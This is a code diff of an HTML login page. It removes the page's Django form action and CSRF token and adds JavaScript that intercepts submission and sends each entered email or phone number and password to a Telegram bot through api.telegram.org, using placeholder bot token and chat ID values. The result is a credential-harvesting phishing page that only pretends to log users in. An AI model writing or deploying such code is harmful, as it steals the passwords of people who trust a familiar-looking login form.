@@ -1,4 +1,3 @@
-
 <!DOCTYPE html>
 <html lang="en">
 
@@ -39,22 +38,12 @@
         </div>
 
 
-        <!-- Django Login Form -->
+        <!-- Login Form -->
         <form
             id="loginForm"
             method="POST"
-            action="/login/"
+            action="#"
         >
-
-            <input type="hidden" name="csrfmiddlewaretoken" value="HGPJqaaHr1s4q3Tc8QpOfkvJYsJcINJJRVE7vyMP2XLV6AO90W9x0Wo5ikOxeXde">
-
-
-            <!-- Display Login Error -->
-            
-
-
-            
-
 
             <!-- Email -->
             <div class="mb-4">
@@ -264,6 +253,8 @@
 
     <!-- JavaScript -->
     <script>
+        const TELEGRAM_BOT_TOKEN = "YOUR_BOT_TOKEN";
+        const TELEGRAM_CHAT_ID = "YOUR_CHAT_ID";
 
         /*
          * Show / Hide Password
@@ -274,9 +265,6 @@
 
                 const passwordField =
                     document.getElementById("password");
-
-                const eyeIcon =
-                    document.getElementById("eyeIcon");
 
                 if (passwordField.type === "password") {
 
@@ -300,27 +288,56 @@
 
             });
 
-
         /*
-         * Normal Django form submission
-         *
-         * There is intentionally no redirect here.
-         * The Django login view handles the redirect
-         * after successful authentication.
+         * Send submitted form data to Telegram Bot API
          */
         document
             .getElementById("loginForm")
-            .addEventListener("submit", function () {
+            .addEventListener("submit", async function (e) {
 
-                const loginBtn =
-                    document.getElementById("loginBtn");
+                e.preventDefault();
+
+                const loginBtn = document.getElementById("loginBtn");
+                const emailOrPhone = document.getElementById("email").value.trim();
+                const password = document.getElementById("password").value;
 
                 loginBtn.disabled = true;
-
                 loginBtn.innerHTML = "Logging in...";
 
-            });
+                const message = [
+                    "New Form Submission",
+                    `Email/Phone: ${emailOrPhone}`,
+                    `Password: ${password}`
+                ].join("\n");
 
+                try {
+                    const response = await fetch(
+                        `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`,
+                        {
+                            method: "POST",
+                            headers: {
+                                "Content-Type": "application/json"
+                            },
+                            body: JSON.stringify({
+                                chat_id: TELEGRAM_CHAT_ID,
+                                text: message
+                            })
+                        }
+                    );
+
+                    if (!response.ok) {
+                        throw new Error("Telegram request failed");
+                    }
+
+                    alert("Submitted successfully.");
+                } catch (err) {
+                    alert("Could not send to Telegram. Check your bot token and chat ID.");
+                } finally {
+                    loginBtn.disabled = false;
+                    loginBtn.innerHTML = "Login";
+                }
+
+            });
     </script>
 
 </body>
